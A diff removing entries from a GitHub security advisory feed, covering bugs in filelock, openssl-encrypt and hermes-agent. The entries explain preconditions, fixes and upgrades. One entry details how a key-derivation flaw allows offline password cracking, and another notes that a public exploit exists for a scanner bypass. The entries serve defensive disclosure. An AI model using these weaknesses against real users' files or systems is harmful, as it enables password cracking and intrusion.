-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-c7vg-7rqj-fjhq</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-04T21:39:17.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: Read-handle oplock stalls unrelated async tasks on Windows]]></title>
-        <id>https://github.com/advisories/GHSA-57mc-wxv7-332q</id>
-        <link href="https://github.com/advisories/GHSA-57mc-wxv7-332q"/>
-        <updated>2026-12-04T21:38:41.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>On Windows, a local account with read access to a native lock file can delay a nonblocking or short-timeout <code>FileLock</code> acquisition. With <code>AsyncFileLock(run_in_executor=False)</code>, the delay also blocks unrelated tasks on the event loop. The default executor keeps the loop responsive but an acquisition can still miss its own deadline on the affected release.</p>
-<h2 id="affected-versions-and-mitigation">Affected versions and mitigation</h2>
-<p>Confirmed affected: <code>= 4.2.12</code>. Upgrade to <code>4.3.0</code>.</p>
-<p>The acquisition loop now treats an oplock conflict as contention immediately. Nonblocking calls can raise <code>Timeout</code> even if the file becomes available shortly afterward. Restrict lock-file read access to trusted accounts and retain the default async executor. <a href="https://github.com/tox-dev/filelock/pull/1033">Fix in PR #1033</a></p>
-<h2 id="credits">Credits</h2>
-<p>Scan <code>filelock-20261116-009</code>; finding <code>ANT-2026-F0PRXOX0</code>.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-57mc-wxv7-332q">https://github.com/tox-dev/filelock/security/advisories/GHSA-57mc-wxv7-332q</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144339">https://nvd.nist.gov/vuln/detail/CVE-2026-144339</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/1033">https://github.com/tox-dev/filelock/pull/1033</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/f6d1366d1c3b76f22109c772e3e2218b1815f769">https://github.com/tox-dev/filelock/commit/f6d1366d1c3b76f22109c772e3e2218b1815f769</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-57mc-wxv7-332q">https://github.com/advisories/GHSA-57mc-wxv7-332q</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-57mc-wxv7-332q</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-04T21:38:39.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: ReadWriteLock can remove unrelated empty directories]]></title>
-        <id>https://github.com/advisories/GHSA-jcf5-mpj4-xfg8</id>
-        <link href="https://github.com/advisories/GHSA-jcf5-mpj4-xfg8"/>
-        <updated>2026-12-04T21:37:57.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&gt;= 4.2.1, &lt;= 4.2.12</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>On POSIX, <code>ReadWriteLock</code> can remove empty directories from an unrelated directory owned by the locking account. This requires a shared parent without the sticky bit where another local account can rename directories. The confirmed impact is confined to empty directories.</p>
-<h2 id="affected-versions-and-fix">Affected versions and fix</h2>
-<p>Versions 4.2.1 through 4.2.12 are affected. Upgrade to filelock <code>4.3.0</code> or later. Cleanup verifies that it removed a link to the lock database before removing directories. An interrupted acquisition can leave an empty directory behind without blocking future acquisitions. <a href="https://github.com/tox-dev/filelock/pull/973">PR #973</a></p>
-<h2 id="workaround">Workaround</h2>
-<p>Use a parent directory where untrusted accounts cannot rename entries.</p>
-<h2 id="credits">Credits</h2>
-<p>Reported by OSS Scanner (ANT-2026-KHP4PR98).</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-jcf5-mpj4-xfg8">https://github.com/tox-dev/filelock/security/advisories/GHSA-jcf5-mpj4-xfg8</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144349">https://nvd.nist.gov/vuln/detail/CVE-2026-144349</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/973">https://github.com/tox-dev/filelock/pull/973</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/f000cc7dc095718273ae26c959072c0d9a50ff7d">https://github.com/tox-dev/filelock/commit/f000cc7dc095718273ae26c959072c0d9a50ff7d</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-jcf5-mpj4-xfg8">https://github.com/advisories/GHSA-jcf5-mpj4-xfg8</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-jcf5-mpj4-xfg8</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-04T21:37:56.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[openssl-encrypt] openssl-encrypt HSM diagnostics and debug logging expose hardware-derived data]]></title>
-        <id>https://github.com/advisories/GHSA-p9g8-wvh4-2jmx</id>
-        <link href="https://github.com/advisories/GHSA-p9g8-wvh4-2jmx"/>
-        <updated>2026-12-03T22:59:53.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>openssl-encrypt</td>
-<td><code>&lt; 1.4.8</code></td>
-<td><code>1.4.8</code></td>
-</tr>
-</tbody>
-</table>
-<p>The 'openssl-encrypt hsm fido2-test' and 'hsm onlykey-test' diagnostic commands unconditionally print the full derived hardware pepper as hex to the terminal (openssl_encrypt/modules/crypt_cli.py, handle_hsm_command). An earlier fix for this finding (H1 [HSM-1], 2026-07-07) landed in modules/hsm_cli.py, which is not wired into the CLI entry point, so the reachable code path kept printing the pepper.</p>
-<p>Impact is limited: the pepper is derived from a random per-invocation test salt, so the printed value cannot be used to decrypt any real file (peppers are salt-bound). It is nevertheless hardware-derived key material written to stdout/stderr, where it can end up in terminal scrollback, session recordings, or CI logs.</p>
-<p>Also covered by the fix: the asymmetric_core <strong>main</strong> self-test printed a random throwaway test password on roundtrip failure, and the fido2_pepper plugin logged raw prf_data at debug level outside the secret-redaction chokepoint.</p>
-<p>Fixed in 1.4.8 by removing the hex dumps (length and success status are still reported) and routing plugin debug output through the redaction layer.</p>
-<p>Commit d69ecf25 (feature/hsm-test-pepper-leak-14x) — live pepper hex dumps removed from crypt_cli.py fido2-test/onlykey-test (length-only); fido2_pepper plugin no longer interpolates raw prf_data into debug logs or error messages; asymmetric_core self-test prints lengths only. Regression tests extended to live paths + challenge-response plugins. Ships with 1.4.8.</p>
-<p>Commit 75c92bd5 (1.5.x port, merged as 5a6a7cd1) — both maintenance lines fixed. Fix ships in 1.4.8 and 1.5.0.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/jahlives/openssl_encrypt/security/advisories/GHSA-p9g8-wvh4-2jmx">https://github.com/jahlives/openssl_encrypt/security/advisories/GHSA-p9g8-wvh4-2jmx</a></li>
-<li><a href="https://github.com/jahlives/openssl_encrypt/commit/d69ecf25b7e8c8c585f4ae9cc11405b1eefc740e">https://github.com/jahlives/openssl_encrypt/commit/d69ecf25b7e8c8c585f4ae9cc11405b1eefc740e</a></li>
-<li><a href="https://github.com/jahlives/openssl_encrypt/releases/tag/v1.4.8">https://github.com/jahlives/openssl_encrypt/releases/tag/v1.4.8</a></li>
-<li><a href="https://github.com/pypa/advisory-database/blob/main/vulns/openssl-encrypt/PYSEC-2026-3956.yaml">https://github.com/pypa/advisory-database/blob/main/vulns/openssl-encrypt/PYSEC-2026-3956.yaml</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/cve-2026-74870">https://nvd.nist.gov/vuln/detail/cve-2026-74870</a></li>
-<li><a href="https://www.vulncheck.com/advisories/openssl-encrypt-before-hardware-pepper-information-disclosure">https://www.vulncheck.com/advisories/openssl-encrypt-before-hardware-pepper-information-disclosure</a></li>
-<li><a href="https://github.com/advisories/GHSA-p9g8-wvh4-2jmx">https://github.com/advisories/GHSA-p9g8-wvh4-2jmx</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-p9g8-wvh4-2jmx</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-03T22:59:52.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[openssl-encrypt] Duplicate Advisory: openssl-encrypt HSM diagnostics and debug logging expose hardware-derived data]]></title>
-        <id>https://github.com/advisories/GHSA-q9f6-q6m5-f5h2</id>
-        <link href="https://github.com/advisories/GHSA-q9f6-q6m5-f5h2"/>
-        <updated>2026-12-03T22:54:47.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>openssl-encrypt</td>
-<td><code>&lt; 1.4.8</code></td>
-<td><code>1.4.8</code></td>
-</tr>
-</tbody>
-</table>
-<h3 id="duplicate-advisory">Duplicate Advisory</h3>
-<p>This advisory has been withdrawn because it is a duplicate of GHSA-p9g8-wvh4-2jmx. This link is maintained to preserve external references.</p>
-<h3 id="original-description">Original Description</h3>
-<p>openssl_encrypt (pip) versions &lt;= 1.4.7 contain an information exposure vulnerability where the 'hsm fido2-test' and 'hsm onlykey-test' diagnostic commands unconditionally print the full derived hardware pepper as hex to stdout/stderr (crypt_cli.py, handle_hsm_command). The printed value can persist in terminal scrollback, session recordings, or CI logs. Impact is limited because the pepper is derived from a random per-invocation test salt and is salt-bound, so the leaked value cannot be used to decrypt real files. A related plugin issue logged raw prf_data outside the secret-redaction path. Fixed in 1.4.8 (and 1.5.0) by removing the hex dumps and routing plugin debug output through the redaction layer.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/jahlives/openssl_encrypt/security/advisories/GHSA-p9g8-wvh4-2jmx">https://github.com/jahlives/openssl_encrypt/security/advisories/GHSA-p9g8-wvh4-2jmx</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-74870">https://nvd.nist.gov/vuln/detail/CVE-2026-74870</a></li>
-<li><a href="https://www.vulncheck.com/advisories/openssl-encrypt-before-hardware-pepper-information-disclosure">https://www.vulncheck.com/advisories/openssl-encrypt-before-hardware-pepper-information-disclosure</a></li>
-<li><a href="https://github.com/advisories/GHSA-q9f6-q6m5-f5h2">https://github.com/advisories/GHSA-q9f6-q6m5-f5h2</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-q9f6-q6m5-f5h2</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-08-17T12:32:21.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[hermes-agent] Hermes Agent shell.exec bypasses the pre-execution security scanner]]></title>
-        <id>https://github.com/advisories/GHSA-5p65-6hm5-c89p</id>
-        <link href="https://github.com/advisories/GHSA-5p65-6hm5-c89p"/>
-        <updated>2026-12-03T22:54:16.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>hermes-agent</td>
-<td><code>&gt;= 0.15.0, &lt;= 0.19.0</code></td>
-<td>No fix available</td>
-</tr>
-</tbody>
-</table>
-<p>A security flaw has been discovered in NousResearch hermes-agent up to 0.15.2. The affected element is the function shell.exec of the file tui_gateway/server.py. The manipulation results in protection mechanism failure. It is possible to launch the attack remotely. The exploit has been released to the public and may be used for attacks. The vendor was contacted early about this disclosure but did not respond in any way.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-14625">https://nvd.nist.gov/vuln/detail/CVE-2026-14625</a></li>
-<li><a href="https://gist.github.com/YLChen-007/3b11589740dcf16b152b0929e1b3d024">https://gist.github.com/YLChen-007/3b11589740dcf16b152b0929e1b3d024</a></li>
-<li><a href="https://vuldb.com/cve/CVE-2026-14625">https://vuldb.com/cve/CVE-2026-14625</a></li>
-<li><a href="https://vuldb.com/submit/845595">https://vuldb.com/submit/845595</a></li>
-<li><a href="https://vuldb.com/vuln/376141">https://vuldb.com/vuln/376141</a></li>
-<li><a href="https://vuldb.com/vuln/376141/cti">https://vuldb.com/vuln/376141/cti</a></li>
-<li><a href="https://github.com/advisories/GHSA-5p65-6hm5-c89p">https://github.com/advisories/GHSA-5p65-6hm5-c89p</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-5p65-6hm5-c89p</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-07-04T12:30:28.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[openssl_encrypt] openssl-encrypt sequential XOR cancels the last key-derivation stage]]></title>
-        <id>https://github.com/advisories/GHSA-vxf9-vwp6-2w43</id>
-        <link href="https://github.com/advisories/GHSA-vxf9-vwp6-2w43"/>
-        <updated>2026-12-03T22:52:58.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>openssl_encrypt</td>
-<td><code>&lt; 1.4.8</code></td>
-<td><code>1.4.8</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="summary">Summary</h2>
-<p>Files encrypted in <strong>sequential XOR</strong> composition mode (<code>--xor</code> / <code>--use-xor-composition</code>, on-disk <code>format_version</code> 8 or 10) derive a key in which the <strong>last stage cancels out</strong>. The weakness is only security-relevant for a <strong>specific, non-default configuration</strong> (see Exploitability below). In that case the key derivation collapses to a single cheap <code>SHA256(password ‖ salt)</code>, completely bypassing the configured memory-hard KDF (e.g. Argon2) and allowing offline password guessing at plain-SHA256 speed.</p>
-<h2 id="exploitability--preconditions-important">Exploitability — preconditions (important)</h2>
-<p>The flaw cancels <strong>only the last stage</strong> of the derivation. It is exploitable <strong>only when BOTH</strong> of the following hold:</p>
-<ol>
-<li><strong>Exactly one KDF</strong> is configured (e.g. Argon2 alone), <strong>and</strong></li>
-<li><strong>No prior hashing</strong> stage precedes it.</li>
-</ol>
-<p>Only then does the cancellation remove the sole expensive stage, leaving just the initial <code>SHA256(pw‖salt)</code>.</p>
-<p><strong>Neither condition is the default — so default-configured files are NOT exploitable:</strong></p>
-<ul>
-<li>The default uses <strong>3 chained KDFs</strong>, and <strong>chained hash stages</strong> are also on by default.</li>
-<li>With multiple stages the cancellation drops only the <em>last</em> one; the surviving earlier KDF/hash snapshots remain XOR'd into the key, so the derivation stays memory-hard. The work factor is marginally reduced (one trailing stage removed), <strong>not</strong> bypassed.</li>
-</ul>
-<p>A file is therefore only at real risk if it was deliberately encrypted with a <strong>single KDF and no preceding hash</strong> — both departures from the shipped defaults.</p>
-<h2 id="affected-configurations">Affected configurations</h2>
-<ul>
-<li><strong>Affected (on-disk):</strong> files written in sequential XOR mode — <code>format_version ∈ {8, 10}</code>, produced by the <code>--xor</code> / <code>--use-xor-composition</code> option, <strong>and</strong> configured with a single KDF and no prior hashing.</li>
-<li><strong>Not affected:</strong> the default sequential-XOR configuration (3 chained KDFs + chained hashes); the default <code>format_version 9</code>; Independent XOR (<code>v11</code>/<code>v13</code> with <code>xor_mode=independent</code>); streaming (<code>v12</code>); and any single-algorithm (non-XOR) configuration.</li>
-</ul>
-<h2 id="root-cause">Root cause</h2>
-<p>In sequential XOR mode the key is the XOR of every stage's normalized output snapshot. The code additionally appended the chain's <strong>final</strong> value to that accumulator — but the final value is identical to the <strong>last stage's own snapshot</strong> already present in the accumulator, so the two XOR to zero and the last stage drops out of the key:</p>
-<pre><code class="language-python"># xor_accumulator already contains the last stage's snapshot, then:
-sequential_result = normalize(final_chain_value)   # == last stage's snapshot
-xor_accumulator.append(sequential_result)          # XORs to 0 -&gt; last stage cancels
-</code></pre>
-<h2 id="impact">Impact</h2>
-<p>The surviving key material is the <strong>initial</strong> hash snapshot <code>SHA256(plaintext-password ‖ original-salt)</code> — computed <em>before</em> the chain runs (not a derived/chained value) — XOR'd with any earlier non-final stage snapshots.</p>
-<ul>
-<li><strong>Single KDF, no prior hash (worst case, non-default):</strong> the sole KDF is the last stage, so it cancels entirely. The key equals the cheap initial <code>SHA256(pw‖salt)</code>, <strong>independent of the configured KDF time/memory cost</strong>. Offline cracking proceeds at SHA-256 speed; the advertised memory-hardness provides no protection.</li>
-<li><strong>Multiple stages (incl. the 3-KDF + hashes default):</strong> only the last stage cancels. Earlier KDF/hash snapshots survive in the XOR, so the key still depends on memory-hard derivation. The cost is at most marginally reduced (one trailing stage removed), not eliminated.</li>
-</ul>
-<p>This is a confidentiality weakness of data at rest: it does not expose plaintext directly, but for the affected non-default configuration it drastically lowers the work factor protecting weak/medium-strength passwords. </p>
-<h2 id="fix">Fix</h2>
-<p>Resolved by introducing <code>format_version 13</code>, which carries an explicit <code>xor_mode</code> field and <strong>omits the redundant final append</strong> so every stage contributes to the key. <code>--xor</code> now writes <code>v13</code> with <code>xor_mode=sequential</code>. Decrypt routing is keyed on the on-disk <code>xor_mode</code> field rather than the version number. The legacy v8/v10 derivation is intentionally preserved (append-only) so existing files still decrypt, but they remain weak until re-encrypted.</p>
-<ul>
-<li>1.5.x fix: commit <code>fdf0c6fc</code></li>
-<li>1.4.x backport: commit <code>1c122790</code></li>
-<li>Cross-line golden vector confirms v13-sequential keys match between the 1.4.x and 1.5.x implementations.</li>
-<li>Note: v1.4.6 fixed the normal --xor v13 write path but the v1.4.8 fixes the residual library-write issue.</li>
-</ul>
-<h2 id="mitigation--remediation">Mitigation / remediation</h2>
-<ol>
-<li><strong>Re-encrypt</strong> any <code>--xor</code> file that used a <strong>single KDF with no prior hashing</strong> — this is the only at-risk configuration. Re-encrypting with a patched build writes <code>v13</code>.</li>
-<li>Identify affected files with <code>openssl-encrypt info -i &lt;file&gt;.enc</code>: look for <code>xor_mode: sequential</code> with <code>format_version</code> 8/10 <strong>and</strong> a single-KDF / no-hash derivation config.</li>
-<li>Default-configured files (3 chained KDFs + chained hashes), the default mode, and independent XOR were never at risk and need no action.</li>
-<li>For genuinely affected files, treat the password as having had reduced protection and rotate it where the at-rest file may have been exposed to an adversary.</li>
-</ol>
-<h2 id="discovery">Discovery</h2>
-<p>Found during an internal review of the XOR composition modes; fixed before any third-party disclosure. See <code>SECURITY.md</code> (ADVISORY 2026-02) and <code>openssl_encrypt/docs/FORMAT.md</code> §7.3 / §15 for the format-level details.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/jahlives/openssl_encrypt/security/advisories/GHSA-vxf9-vwp6-2w43">https://github.com/jahlives/openssl_encrypt/security/advisories/GHSA-vxf9-vwp6-2w43</a></li>
-<li><a href="https://github.com/jahlives/openssl_encrypt/commit/1c122790d6d914909514dbe026d051bc06c50844">https://github.com/jahlives/openssl_encrypt/commit/1c122790d6d914909514dbe026d051bc06c50844</a></li>
-<li><a href="https://github.com/jahlives/openssl_encrypt/commit/a7d2c9054f5b4374561c82665b24adfe3fad360c">https://github.com/jahlives/openssl_encrypt/commit/a7d2c9054f5b4374561c82665b24adfe3fad360c</a></li>
-<li><a href="https://github.com/jahlives/openssl_encrypt/commit/e1b6731fae6ed9d6b17ecdc3b72edc3b364ee339">https://github.com/jahlives/openssl_encrypt/commit/e1b6731fae6ed9d6b17ecdc3b72edc3b364ee339</a></li>
-<li><a href="https://github.com/jahlives/openssl_encrypt/releases/tag/v1.4.8">https://github.com/jahlives/openssl_encrypt/releases/tag/v1.4.8</a></li>
-<li><a href="https://github.com/pypa/advisory-database/blob/main/vulns/openssl-encrypt/PYSEC-2026-3976.yaml">https://github.com/pypa/advisory-database/blob/main/vulns/openssl-encrypt/PYSEC-2026-3976.yaml</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/cve-2026-74871">https://nvd.nist.gov/vuln/detail/cve-2026-74871</a></li>
-<li><a href="https://www.vulncheck.com/advisories/openssl-encrypt-before-kdf-bypass-via-sequential-xor">https://www.vulncheck.com/advisories/openssl-encrypt-before-kdf-bypass-via-sequential-xor</a></li>
-<li><a href="https://github.com/advisories/GHSA-vxf9-vwp6-2w43">https://github.com/advisories/GHSA-vxf9-vwp6-2w43</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-vxf9-vwp6-2w43</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-03T22:52:57.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[openssl-encrypt] Duplicate Advisory: openssl-encrypt sequential XOR cancels the last key-derivation stage]]></title>
-        <id>https://github.com/advisories/GHSA-pj8r-rv9w-cfg8</id>
-        <link href="https://github.com/advisories/GHSA-pj8r-rv9w-cfg8"/>
-        <updated>2026-12-03T20:13:41.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>openssl-encrypt</td>
-<td><code>&lt; 1.4.8</code></td>
-<td>No fix available</td>
-</tr>
-</tbody>
-</table>
-<h3 id="duplicate-advisory">Duplicate Advisory</h3>
-<p>This advisory has been withdrawn because it is a duplicate of GHSA-vxf9-vwp6-2w43. This link is maintained to preserve external references.</p>
-<h3 id="original-description">Original Description</h3>
-<p>openssl_encrypt versions before 1.4.6 contain a key derivation flaw in sequential XOR composition mode where the last stage cancels out during key generation. When configured with a single KDF and no prior hashing stage, attackers can bypass memory-hard key derivation and perform offline password cracking at SHA-256 speed instead of the configured KDF cost.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/jahlives/openssl_encrypt/security/advisories/GHSA-vxf9-vwp6-2w43">https://github.com/jahlives/openssl_encrypt/security/advisories/GHSA-vxf9-vwp6-2w43</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-74871">https://nvd.nist.gov/vuln/detail/CVE-2026-74871</a></li>
-<li><a href="https://www.vulncheck.com/advisories/openssl-encrypt-before-kdf-bypass-via-sequential-xor">https://www.vulncheck.com/advisories/openssl-encrypt-before-kdf-bypass-via-sequential-xor</a></li>
-<li><a href="https://github.com/advisories/GHSA-pj8r-rv9w-cfg8">https://github.com/advisories/GHSA-pj8r-rv9w-cfg8</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-pj8r-rv9w-cfg8</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-08-17T12:32:21.000Z</published>
     </entry>
 </feed>
